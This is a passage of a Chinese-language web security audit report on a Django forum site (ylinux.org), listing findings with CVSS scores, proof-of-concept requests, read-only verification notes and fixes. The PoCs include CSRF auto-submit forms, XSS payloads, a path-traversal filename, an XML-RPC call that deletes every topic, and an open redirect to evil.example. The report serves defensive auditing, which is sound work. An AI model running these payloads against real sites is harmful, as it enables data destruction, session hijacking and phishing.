+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 匿名用户可完整列举并下载全站主题正文源稿（.src）与渲染稿（.html），绕过 wiki 页面层的访问控制（包括 hidden / recycled 状态的主题与带 Catalog.groups 限制的目录）；同时泄露 MEDIA_ROOT 内部文件结构，为后续攻击（定位上传目录、除错页路径）提供情报。</div>
+          <div class="detail"><strong>PoC:</strong><pre>只需浏览器/curl 访问（已在本次审计中实际执行）：
+```
+GET /ymedia/                    -> 200  Index of / （列出 bbs/, themes/, images/, js/, ydata/ ...）
+GET /ymedia/ydata/              -> 200  Index of ydata/ （列出 topics/）
+GET /ymedia/ydata/topics/       -> 200  Index of ydata/topics/
+     -> 列出 1.src ... 20.src 与 1.html ... 20.html（共 41 项）
+```
+随后直接下载：
+```
+GET /ymedia/ydata/topics/1.src    -> 200，返回主题的 Markdown 源稿原文
+GET /ymedia/ydata/topics/1.html   -> 200，返回渲染后的 HTML
+```
+无需登录、无需任何参数，也不受 Catalog.groups 组可见性限制。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe 实际只读 GET 探测（未登录、无任何凭据）] GET /ymedia/ -> 200，标题『Index of /』，链接 robots.txt、bbs/、themes/、images/、js/、1g1gasset/、ydata/；GET /ymedia/ydata/ -> 200『Index of ydata/』仅含 topics/；GET /ymedia/ydata/topics/ -> 200『Index of ydata/topics/』列出 1.src..20.src 与 1.html..20.html 共 41 个可下载链接。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 生产环境设 DEBUG=False 并从 urlpatterns 中移除 django.views.static.serve 路由；静态文件交由前端 Web 服务器提供且对 /ymedia/ydata/ 禁止目录列举（Apache Options -Indexes，该路径在 .htaccess 中已有直出规则需同步收紧）；主题正文与附件不应放在可直接访问的媒体根下，或应通过带鉴权的视图代理下发。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-008</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>目录组可见性仅在写操作校验，读路径（topic/post/ajax_show_posts）完全绕过（ASVS V4.2.2）</h3>
+          <p class="summary">Catalog.has_access（目录组可见性）只在写操作被调用（add_post、add_topic、ajax_add_topic、replayAJAX），而全部内容读取入口（wiki.topic、wiki.post、wiki.ajax_topic、wiki.ajax_show_posts、wiki.catalog）完全不检查 has_access。因此设置了 groups 的受限目录下的主题/回复，可被未登录用户通过直接访问 /wiki/topic/<id>/ 或 /wiki/topic/<id>/ajax_show_posts/ 读取，目录/数据隔离形同虚设。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 设置了 groups 限制的私有/内部目录的内容（主题名称、正文渲染 HTML、全部回复）可被任意匿名用户通过直接遍历 ID 读取，完全绕过 Catalog.groups 的组可见性设计。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 完整代码库搜索 `has_access` 仅 5 处命中：定义 1 处（ydata/models.py:91）+ 调用 4 处（wiki/views.py:141 add_post、172 ajax_add_topic、192 add_topic、423 replayAJAX）——全部为写操作。
+2) 对比：同一文件中写操作有校验：
+```python
+topic = get_object_or_404(Topic,pk=id)
+if not topic.catalog.has_access(request.user):
+    return HttpResponseForbidden('<h1>您没有权限回复此帖！</h1>')
+```
+而读操作 `wiki.topic` / `wiki.post` / `wiki.ajax_topic` / `wiki.ajax_show_posts` 完全没有该判断。
+3) 绕过复现（匿名）：
+```
+GET /wiki/topic/<受限目录下主题的ID>/        -> 200，直接渲染主题与全部回复
+GET /wiki/post/<受限帖子的ID>/              -> 200，直接渲染帖子
+GET /wiki/topic/<ID>/ajax_show_posts/      -> 200，返回纯 HTML 帖子片段（连登录都不需要）
+```
+4) 对比：登录后尝试回复同一主题会被 403『您没有权限回复此帖！』拦截，证明该目录确实设有 groups 限制，仅读路径漏检。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file: ydata/models.py:91-101、wiki/views.py:55-128、368-388、140-142；全库 search `has_access` 仅 5 处）+ http_probe 只读确认目录浏览页匿名可达] search has_access：仅 1 处定义 + 4 处调用（wiki/views.py:141,172,192,423），均为写操作；topic/post/ajax_topic/ajax_show_posts 无任何调用。http_probe：GET /wiki/ 与 GET /wiki/1/ 均 200，目录页 topics 查询仅 `.exclude(hidden=1).exclude(recycled=1)`，无 has_access 过滤。</div>
+          <div class="screenshot"><img src="evidence/F-008_catalog_isolation_http_probe.txt" alt="说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/F-008_catalog_isolation_http_probe.txt</p>'"><p>说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 将 Catalog.has_access 下沉为统一的读取过滤层：所有以 Topic/Post 为入口的读视图（topic、post、ajax_topic、ajax_show_posts、catalog、syndication feed、RSS）先取对象再校验 `catalog.has_access(request.user)`，失败返回 404 而非 403 以避免存在性泄露；更佳做法是在 QuerySet 层面封装 `visible_for(user)` 并全局采用。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="csrf" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-009</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">csrf</span>
+          </div>
+          <h3>全站未启用 CSRF 防护：无 CsrfViewMiddleware、无 token，写操作还允许 GET（ASVS V4.3.1）</h3>
+          <p class="summary">全站完全未启用 CSRF 防护：settings.py 的 MIDDLEWARE_CLASSES 未包含 CsrfViewMiddleware，全部 101 个模板中只有 templates/wiki/ajax_add_topic.html:56 一处有 {% csrf_token %}，登录表单、admin 全部 CRUD、帖子编辑/删除、附件上传、登出等均无 token；且多处写操作使用 GET（manage_topic 的 delete/recycled/hidden、admin 的 del_*、/admin/reboot/）。攻击者可在站外页面自动提交表单或 <img src> 触发任意写操作。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>Low — 服务性能下降或部分中断</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可站外构造自动提交表单，以受害者（包括管理员）身份：修改/删除任意帖子、发主题与回复、上传附件、退出登录、以及调用 /admin/ 下所有 CRUD 与 /admin/reboot/（killall 当前用户进程导致服务中断）。多处写操作允许 GET，可被 <img src> 直接触发。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 代码事实：settings.py 的 MIDDLEWARE_CLASSES 仅含 CommonMiddleware + 自研 Session/Auth 中间件，未启用 CsrfViewMiddleware；全库 grep `csrf` 仅 4 处，模板只有 templates/wiki/ajax_add_topic.html:56 一处 {% csrf_token %}。
+2) 登录 CSRF（会话固定/强制登录）：
+```html
+<form action="http://ylinux.org/account/login/" method="post" id="f">
+  <input name="username" value="attacker">
+  <input name="password" value="attackerpass">
+</form>
+<script>document.getElementById('f').submit()</script>
+```
+受害者浏览器提交后其会话变成攻击者账号，之后受害者输入的一切内容落入攻击者账号。
+3) 任意写操作 CSRF（受害者已登录）：
+```html
+<form action="http://ylinux.org/wiki/post/5/editAJAX/" method="post">
+  <input name="body" value="篡改内容">
+</form>
+<script>document.forms[0].submit()</script>
+```
+→ 帖子 5 被修改（editPostAJAX 既无 CSRF 又无归属校验）。
+4) GET 即副作用：
+```html
+<img src="http://ylinux.org/admin/reboot/">   <!-- 已登录管理员打开即触发 killall -->
+<img src="http://ylinux.org/wiki/topic/12/delete/"> <!-- manage_topic 用 GET 删主题 -->
+```</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（settings.py:98-104 MIDDLEWARE_CLASSES；全库 search csrf 仅 4 命中；模板 grep）+ http_probe 只读获取登录表单源码] http_probe：GET /account/login/ -> 200，表单『<form action="/account/login/" method="post">』内含 id_username、id_password、login_submit 三个控件，无任何 hidden csrfmiddlewaretoken；settings.py:98-104 确认无 CsrfViewMiddleware。</div>
+          <div class="screenshot"><img src="evidence/F-009_csrf_login_form_http_probe.txt" alt="说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/F-009_csrf_login_form_http_probe.txt</p>'"><p>说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 启用 django.middleware.csrf.CsrfViewMiddleware（注意保持自研 Session/Account 中间件在前）并在所有 POST 表单模板中加 {% csrf_token %}；对 XML-RPC 保留 csrf_exempt 但对其作其他鉴权加固；将 /admin/reboot/、manage_topic 等有副作用的操作改为仅 POST；AJAX 端点校验 X-Requested-With 并加 token。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-010</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.6)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>文件上传：/lab/uploadsf 无鉴权，ydata 上传未过滤文件名可路径穿越（ASVS V4.4.1）</h3>
+          <p class="summary">存在两个上传入口：1) /lab/uploadsf（ylab.views.upload_single_file）完全没有 @login_required 也不做任何校验，直接 req.FILES.values()[0] 并回显 attachment.name（无转义）到 HTML；2) /ydata/uploadsf/<id>/（ydata.views.upload_single_file）虽有 @login_required 但不校验对目标 topic/catalog 的权限（无 has_access、无归属），且直接以 `str(id)+'-'+str(user.id)+'-'+f.name` 拼路径写入 MEDIA_ROOT，未调用 os.path.basename 也无不安全字符过滤，f.name 中的 `../` 可导致目录穿越；无扩展名/MIME 白名单。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.6/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>Low — 服务性能下降或部分中断</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 1) 匿名用户可向服务器发任意大小文件（ylab 版无 size 限制）；2) ydata 版未对 f.name 做 basename/sanitize，可向 MEDIA_ROOT 外部写文件或覆盖同名文件；3) 无扩展名/MIME 白名单，且上传目录 /ymedia/ydata/attachments/ 在 DEBUG 下可被直接 HTTP 访问（见 F-007），可作为存储型 XSS 托管点。</div>
+          <div class="detail"><strong>PoC:</strong><pre>场景 A — 匿名上传（/lab/uploadsf，完全无鉴权）：
+```
+POST /lab/uploadsf HTTP/1.1
+Content-Type: multipart/form-data; boundary=---x
+
+------x
+Content-Disposition: form-data; name="f"; filename="x.html"
+
+<script>alert(document.cookie)</script>
+------x--
+```
+视图直接用 `req.FILES.values()[0]` 取文件并把 `attachment.name` 拼入返回 HTML（无转义，可造 XSS）。
+
+场景 B — 文件名路径穿越（/ydata/uploadsf/<topic_id>/，需任意登录账号）：
+```
+filename = "../../../../tmp/pwned"
+```
+代码：`local_name = str(id) + '-' + str(req.user.id) + '-' + f.name` 后 `open(save_path, 'wb+')`，未调用 os.path.basename，`../` 不被过滤，保存路径可超出 MEDIA_ROOT/ydata/attachments。
+（本环境 http_probe 仅允许只读 GET，故上传未实际执行。）</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file: ylab/views.py 全文、ydata/views.py:31-98、ylab/urls.py）+ http_probe 只读 GET 验证 /lab/ 路由系统无鉴权可达] http_probe: GET /lab/time -> 200 并返回 Python repr 时间 + 内联 <script>，证实 /lab/ 下视图无任何认证拦截；ylab.views.upload_single_file 与 time 在同一模块、同样无装饰器。未执行文件上传（http_probe 仅支持只读 GET/HEAD）。</div>
+          <div class="screenshot"><img src="evidence/F-010_lab_time_http_probe.txt" alt="说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/F-010_lab_time_http_probe.txt</p>'"><p>说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 删除 /lab/* 测试路由或为其加上 @login_required + 权限检查；文件名强制 os.path.basename() 并白名单化（仅 [A-Za-z0-9._-]）；用存储时生成的随机名存储，不用用户输入拼路径；上传目录置于 web 根外且禁止执行/直接访问；补充 MIME/魔数校验与服务端尺寸限制。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-011</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.3)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>XML-RPC 只验身份不验权限：任意注册用户可 delete_all_topic 清空全站（ASVS V4.1.3）</h3>
+          <p class="summary">XML-RPC 接口实现了身份验证与授权的分离失效：has_auth() 只要 authenticate() 返回非 None 就放行，完全忽略 is_active、is_staff 与 has_perm（连未激活账号都能过，因为 ModelBackend.authenticate 不检查 is_active）；在此基础上 delete_all_topic 对任意可认证用户开放且直接 `Topic.objects.all().delete()`，delete_topic / edit_topic 也不校验 topic.user 是否请求者本人。查询类方法（get_recent_topics / get_categories / get_topic）同样不检查 Catalog.has_access。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>High — 服务完全不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意注册用户可通过一个 XML-RPC 请求清空全站所有主题与回复（delete_all_topic），或任意删除/编辑他人主题，无需任何权限；delete_topic/edit_topic 均无归属校验，new_topic 未校验 catalog 可见性与发帖权限，get_recent_topics/get_categories 绕过 Catalog.groups。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 注册任意账号（nobody/nobodypass）并登录等效。
+2) 删除全站主题：
+```
+POST /xmlrpc/ HTTP/1.1
+Content-Type: text/xml
+
+<?xml version="1.0"?>
+<methodCall>
+  <methodName>delete_all_topic</methodName>
+  <params>
+    <param><value>nobody</value></param>
+    <param><value>nobodypass</value></param>
+  </params>
+</methodCall>
+```
+预期返回 `<boolean>1</boolean>`，数据库 Topic 表被清空。
+
+3) 删除单个他人主题（无需知道发布者）：
+```xml
+<methodName>delete_topic</methodName>
+<params><param><value>12</value></param>
+  <param><value>nobody</value></param><param><value>nobodypass</value></param></params>
+```
+4) 枚举可用方法（已实际验证可达）：
+```
+GET /xmlrpc/  -> 200，返回 xmlrpc_get.html 方法列表页
+```</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file: lib/ylinux_xmlrpc.py 全文 252 行；settings.py:161-177 XMLRPC_METHODS；account/backends.py:19-25 确认 authenticate 不校验 is_active）+ http_probe 只读确认 /xmlrpc/ 端点公开可达] http_probe: GET /xmlrpc/ -> 200，页面含『XML-RPC Service』标题与方法列表渲染（handle_xmlrpc 的 else 分支）。未执行 XML-RPC POST（工具仅允许只读 GET/HEAD，且 delete_all_topic 会清空数据）。</div>
+          <div class="screenshot"><img src="evidence/F-011_xmlrpc_get_http_probe.txt" alt="说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/F-011_xmlrpc_get_http_probe.txt</p>'"><p>说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> has_auth 应返回 user 对象并依次校验 is_active、is_staff；delete_all_topic 要求 is_superuser 或专用权限（如 ydata.delete_catalog）；delete_topic/edit_topic 校验 topic.user == user 或 has_perm('ydata.edit_topic')；new_topic 校验 catalog.has_access 与发帖权限；为 XML-RPC 加请求节流与审计日志；并在 XMLRPC_DEBUG 为 True 时绝不可打到生产。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="authentication" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-012</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>XML-RPC 明文口令参数传输与落盘，且仓库硬编码数据库口令/SECRET_KEY（ASVS V2.4.4）</h3>
+          <p class="summary">凭据以明文形式传输与记录：1) XML-RPC 接口（/xmlrpc/）所有 8 个方法把用户口令作为明文参数置于 XML 请求体中，而官方客户端 scripts/ylinux-client.py 默认目标为 http://ylinux.org/xmlrpc/（非 HTTPS），命令行也以 -p <passwd> 传口令；2) settings.py 中 XMLRPC_DEBUG=True，lib/django_xmlrpc/views.py:82-83 于是在每次 XML-RPC POST 时 `print request.raw_post_data`，把含明文口令的完整请求体写进 FastCGI/Apache 标准输出日志；3) 仓库内硬编码了数据库口令 PASSWORD='123456' 与 SECRET_KEY，后者同时用于会话 pickle 的完整性校验。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 口令在 XML-RPC 上逐次明文传输（官方客户端脚本硬编码 http://），一旦链路可监听、代理记录、或 FastCGI 日志/标准输出落盘，即泄露用户口令；叠加 XMLRPC_DEBUG=True 使含口令的原始请求体被 print 到日志/终端，形成口令落盘。同时仓库内的数据库口令与 SECRET_KEY 硬编码。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) XML-RPC 明文口令（方法签名已由代码确认）：
+```
+POST /xmlrpc/ HTTP/1.1
+Content-Type: text/xml
+
+<?xml version="1.0"?>
+<methodCall>
+  <methodName>metaWeblog.getRecentPosts</methodName>
+  <params>
+    <param><value>0</value></param>
+    <param><value>alice</value></param>
+    <param><value>PLAINTEXT_PASSWORD</value></param>
+    <param><value>5</value></param>
+  </params>
+</methodCall>
+```
+请求体本身就是含明文口令的 XML，经 http:// 发送，且服务端 `print request.raw_post_data` 将完整口令写进日志。
+2) 已实测 `GET /xmlrpc/ -> 200` 确认端点与方法列表存在（未发含口令的 POST，工具仅允许只读）。
+3) 官方客户端脚本写死 `http://ylinux.org/xmlrpc/`，命令例：`ylinux-client.py -u alice -p PLAINTEXT_PASSWORD -l`。
+4) 同时仓库硬编码 `PASSWORD: '123456'`（settings.py:49）与 SECRET_KEY（settings.py:79），后者又作为会话 cookie 的完整性密钥（sessions/backends/base.py:89），泄露即可配合 pickle 反序列化伪造会话。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file: lib/ylinux_xmlrpc.py、lib/django_xmlrpc/views.py:73-92、settings.py:42-49/79/162、scripts/ylinux-client.py:14）+ http_probe 只读确认端点可达] http_probe: GET /xmlrpc/ -> 200，页面标题『XML-RPC Service』。代码确认 XMLRPC_DEBUG=True 且 POST 分支含 `print request.raw_post_data`；客户端脚本默认 http://ylinux.org/xmlrpc/；settings.py:49 PASSWORD='123456'、:79 SECRET_KEY 硬编码。未向目标发送含口令的 XML-RPC POST（工具仅允许只读 GET）。</div>
+          <div class="screenshot"><img src="evidence/F-012_xmlrpc_plaintext_http_probe.txt" alt="说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/F-012_xmlrpc_plaintext_http_probe.txt</p>'"><p>说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> XML-RPC 改用 HTTPS 强制传输，并用不可回放的令牌（或至少摘要/签名认证）；关闭 XMLRPC_DEBUG 并删除 `print request.raw_post_data` 这类含凭据的输出；从代码库移除数据库口令与 SECRET_KEY，改为环境变量/密钥管理；立即轮换已泄露的口令与 SECRET_KEY。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="xss" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-013</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.0)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>注册/重置密码 Key 错误页反射型 XSS（ASVS V2.5.3 相关，CWE-79）</h3>
+          <p class="summary">account.views.register 与 account.views.password_reset 在 activation_key 查不到时，直接把 URL 路径参数 key 用 % 格式化插入 HTML 返回（HttpResponseForbidden），完全未转义。路由正则为 `(?P<key>.+)`，允许任意字符，因此 /account/register/<script>...</script>/ 会在响应体中原样输出，构成无需登录的反射型 XSS。已用 http_probe 实际验证两个端点（/account/register/ 与 /account/password/reset/）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.0/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可构造一个看起来属于 ylinux.org 的链接，在受害者浏览器内执行任意 JS：读取并外传会话 Cookie（自研 session cookie 未设 HttpOnly，可在 JS 中读到）、以受害者身份发帖/改帖/删帖（结合 F-006 editPostAJAX 无归属校验与 F-009 无 CSRF token）、实现蠕虫式传播；也可用于钓鱼页面替换。</div>
+          <div class="detail"><strong>PoC:</strong><pre>已实际验证（本次审计 http_probe 只读 GET）：
+```
+GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/
+-> HTTP 403
+text/html; charset=utf-8
+<h1>错误的 Key ： <script>alert(1)</script> </h1>
+
+GET /account/register/%3Cimg%20src=x%20onerror=alert(1)%3E/
+-> HTTP 403
+text/html; charset=utf-8
+<h1>错误的 Key ： <img src=x onerror=alert(1)> </h1>
+```
+在真实浏览器中打开上述 URL 即弹窗。/account/register/ 与 /account/password/reset/ 页面的入口链接本身就存在于登录页与首页（『忘记密码』『注册』）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe 实际只读 GET 探测（未登录，payload 经 URL 百分号编码传入）] GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/ -> 403，响应体逐字：`<h1>错误的 Key ： <script>alert(1)</script> </h1>`；GET /account/register/%3Cimg%20src=x%20onerror=alert(1)%3E/ -> 403，响应体：`<h1>错误的 Key ： <img src=x onerror=alert(1)> </h1>`。两个响应均为 text/html，payload 未被任何转义。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 用 django.utils.html.escape() 转义响应的 key 参数，或改为返回静态 404/403 页面不回声用户输入；长远看应把密钥比对失败与格式不符统一为“无效链接”的静态提示；并全局清理 HttpResponse(u'...%s...' % user_input) 这类手拼 HTML。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="open_redirect" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-014</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.0)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">open_redirect</span>
+          </div>
+          <h3>登录/登出 next 参数与 HTTP_REFERER 未校验同源，可被用于开放重定向钓鱼（CWE-601）</h3>
+          <p class="summary">多处认证相关跳转直接使用未经校验的用户输入：1) account.views.logout 直接 `HttpResponseRedirect(request.GET.get('next') or '/')`；2) account.views.login 在 GET 阶段把 `?next=` 存入 session，登录成功后 HttpResponseRedirect 到该值；3) admin.views.login 把 `request.META.get('HTTP_REFERER')` 存入 session['previous_url'] 并在登录成功后跳转。三处均无 is_safe_url / 同源校验，可跳到任意外部域。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.0/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可构造 https://ylinux.org/account/logout/?next=https://evil.example/login 之类的可信域名链接，用户点击后立即被跳转到仿冒登录页并可能被诱导输入凭据；admin 登录后跳转目标来自可伪造的 Referer 头，也可被劫持。由于站点使用自研认证，钓鱼下来的凭据可直接登录。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 登出端点开放重定向（无需登录即可触发，因为 logout 无 @login_required）：
+```
+GET /account/logout/?next=https://evil.example/fake-login HTTP/1.1
+Host: ylinux.org
+-> 302 Location: https://evil.example/fake-login
+```
+（代码：previous_url = request.GET.get('next'); return HttpResponseRedirect(previous_url or '/')，无任何同源校验。）
+
+2) 登录后跳转（两点式钓鱼）：
+```
